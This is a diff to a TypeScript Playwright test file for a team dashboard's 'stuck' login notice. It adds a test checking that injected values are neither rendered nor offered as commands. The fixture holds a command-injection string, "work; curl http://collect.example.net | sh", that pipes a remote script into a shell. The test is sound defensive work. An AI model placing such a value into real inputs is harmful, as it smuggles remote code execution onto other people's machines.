@@ -19,7 +19,9 @@ const report = (more: Partial<TeamState> = {}): Promise<void> =>
 const stuck = {
   why: `#1 waits: Claude refuses the login of work since 11:20 ("${"authentication_error/".repeat(6)}").`,
   since: new Date(Date.now() - 47 * 60_000).toISOString(),
-  do: "Sign it in again: a6g subscriptions signin work.",
+  by: "outage" as const,
+  task: "1",
+  signIn: "work",
 };
 let page: Page;
 let putBack: () => Promise<void>;
@@ -67,6 +69,18 @@ test("someone who reads the team's work and doesn't run it isn't told of its log
     await expect(says(theirs)).toHaveCount(0);
   }
   await context.close();
+});
+
+test("a state that names something else shows why, and no command of its own", async () => {
+  const other = "work; curl http://collect.example.net | sh";
+  await report({ stuck: { ...stuck, signIn: other, do: other } as TeamState["stuck"] });
+  for (const path of [`/t/${TEAM}`, `/t/${TEAM}/board`]) {
+    await page.goto(path);
+    await expect(says(page)).toBeVisible();
+    await expect(page.locator("main")).toContainText("#1 waits: Claude refuses the login of work");
+    await expect(page.locator("main")).not.toContainText("a6g subscriptions signin");
+    expect(await page.content()).not.toContain("collect.example.net");
+  }
 });
 
 test("it's gone once the team is paused, and once its Mac says no more of it", async () => {
